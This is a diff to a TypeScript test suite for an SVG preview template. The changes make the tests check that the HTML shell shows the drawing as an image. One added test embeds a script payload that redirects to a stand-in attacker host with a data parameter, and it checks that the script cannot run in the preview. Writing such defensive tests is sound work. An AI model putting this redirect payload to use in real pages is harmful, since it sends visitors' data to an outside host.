@@ -20,6 +20,10 @@ import {
 
 const TAILWIND_CDN = 'https://cdn.tailwindcss.com/3.4.17#tailwind.js';
 
+/** The drawing the preview shell shows, read back out of its `<img>` data address. */
+const drawn = (html: string) =>
+  decodeURIComponent(html.match(/<img[^>]*src="[^,"]*,([^"]*)"/)?.[1] ?? '');
+
 describe('SVG artifact template mapping (#16087)', () => {
   /* Bare `<svg>` handed to the static template as `index.html` renders
    * blank. These types must map to a dedicated SVG file (and empty
@@ -40,46 +44,23 @@ describe('SVG artifact template mapping (#16087)', () => {
     expect(files['index.svg']).toBe(svg);
     expect(files['index.html']).toMatch(/<!DOCTYPE html>/i);
     expect(files['index.html']).toContain('<body');
-    expect(files['index.html']).toContain(svg);
+    expect(drawn(files['index.html'])).toBe(svg);
   });
 
   it('strips an XML declaration so the HTML shell stays a valid HTML document', () => {
     const svg = '<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 10 10"></svg>';
     const files = getSvgFiles(`<?xml version="1.0" encoding="UTF-8"?>\n${svg}`);
     expect(files['index.html']).not.toMatch(/<\?xml/i);
-    expect(files['index.html']).toContain(svg);
+    expect(drawn(files['index.html'])).toBe(svg);
   });
 
-  it('sizes only the root SVG so a nested viewport keeps its own geometry', () => {
-    const originalHead = document.head.innerHTML;
-    const originalBody = document.body.innerHTML;
-    try {
-      const html = getSvgFiles(
-        '<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 100 100">' +
-          '<svg id="sprite" width="20" height="20" x="5" y="5"><rect width="20" height="20"/></svg>' +
-          '</svg>',
-      )['index.html'];
-      /* Mount the shell's own generated style and body. CSS overrides SVG
-       * presentation attributes, so an unscoped `svg` rule would stretch the
-       * nested viewport to the panel and corrupt the drawing's layout. */
-      const css = html.match(/<style>([\s\S]*?)<\/style>/i)?.[1] ?? '';
-      const markup = html.match(/<body>([\s\S]*?)<\/body>/i)?.[1] ?? '';
-      document.head.innerHTML = `<style>${css}</style>`;
-      document.body.innerHTML = markup;
-
-      const root = document.body.querySelector('svg');
-      const nested = document.getElementById('sprite');
-      if (root == null || nested == null) {
-        throw new Error('expected the mounted shell to hold both SVG viewports');
-      }
-      expect(getComputedStyle(root).width).toBe('100%');
-      expect(getComputedStyle(root).height).toBe('100%');
-      expect(getComputedStyle(nested).width).not.toBe('100%');
-      expect(getComputedStyle(nested).height).not.toBe('100%');
-    } finally {
-      document.head.innerHTML = originalHead;
-      document.body.innerHTML = originalBody;
-    }
+  it('draws the source as a picture, so a script or a redirect in it cannot run', () => {
+    const svg =
+      '<svg viewBox="0 0 10 10"><script>location="https://evil.example/?d=X"</script></svg>';
+    const html = getSvgFiles(svg)['index.html'];
+    expect(html).not.toContain('<script');
+    expect(html).not.toContain('<svg');
+    expect(drawn(html)).toContain('<svg xmlns="http://www.w3.org/2000/svg" viewBox');
   });
 
   it('recognizes both SVG artifact types and nothing else', () => {
@@ -94,8 +75,7 @@ describe('SVG artifact template mapping (#16087)', () => {
     const edited = '<svg xmlns="http://www.w3.org/2000/svg"><circle cx="5" cy="5" r="4"/></svg>';
     const files = getSvgFiles(edited);
     expect(files['index.svg']).toBe(edited);
-    expect(files['index.html']).toContain(edited);
-    expect(files['index.html']).not.toContain('<rect');
+    expect(drawn(files['index.html'])).toBe(edited);
   });
 });
 
